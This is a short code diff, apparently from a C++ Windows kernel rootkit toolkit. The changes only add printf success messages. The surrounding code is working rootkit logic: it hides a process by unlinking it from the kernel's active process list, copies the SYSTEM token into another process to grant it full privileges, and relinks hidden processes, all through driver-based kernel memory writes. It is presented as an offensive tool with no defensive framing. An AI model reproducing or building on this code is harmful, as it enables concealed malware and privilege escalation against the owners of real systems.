@@ -86,6 +86,7 @@ void Kit::hideprocessbypid(UINT64 pid) {
     // forward patch should be the same
     driver.Write(forward + 0x8, backward);
     driver.Write(backward, forward);
+    printf("hid process\n");
 }
 
 
@@ -100,6 +101,7 @@ void Kit::tokenupgrader(UINT64 pid) {
     driver.Read(&systemtoken, systemeprocess + offsets.EP_Token, 0x8);
 
     driver.Write(processtoupgrade + offsets.EP_Token, systemtoken);
+    printf("Upgraded token!\n");
     //this should work
 }
 
@@ -108,6 +110,7 @@ void Kit::tokenupgradebyaddr(UINT64 addr) {
     UINT64 systemtoken;
     driver.Read(&systemtoken, systemeprocess + offsets.EP_Token, 0x8);
     driver.Write(addr + offsets.EP_Token, systemtoken);
+    printf("Upgraded token!\n");
 }
 
 void Kit::unhidebyaddr(UINT64 addr) { //puts the address after system bc thats stable i guess
@@ -122,6 +125,7 @@ void Kit::unhidebyaddr(UINT64 addr) { //puts the address after system bc thats s
     driver.Write(sysflink + 0x8, addr + offsets.EP_ActiveProcessLinks);
     //patching the system process, changes flink -> my own flink
     driver.Write(systemeprocess + offsets.EP_ActiveProcessLinks, addr + offsets.EP_ActiveProcessLinks);
+    printf("succeeded!\n");
 }
 
 
